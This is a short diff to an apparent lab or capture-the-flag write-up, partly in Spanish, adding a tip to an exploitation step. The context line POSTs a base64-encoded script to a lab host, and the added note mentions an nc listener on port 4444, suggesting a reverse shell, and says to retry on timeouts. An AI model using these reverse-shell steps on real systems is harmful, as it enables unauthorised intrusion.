@@ -100,6 +100,10 @@ EOF
 httpx -m POST -d user 'charlie' -d script "$(base64 ex.sh)" http://10.168.192.7:80
 ```
 
+> Si da `ReadTimeout: timed out` con el listener confirmado corriendo (`sudo lsof -i :4444`
+> muestra el proceso `nc` ahí), no toques nada — reintentá el mismo `httpx` de nuevo sin cambiar
+> `ex.sh`. Nos pasó igual en Weak Firewall: es un hiccup transitorio del lab, no un problema real.
+
 ---
 
 ## 4. What Time Is (puerto NTP 123)
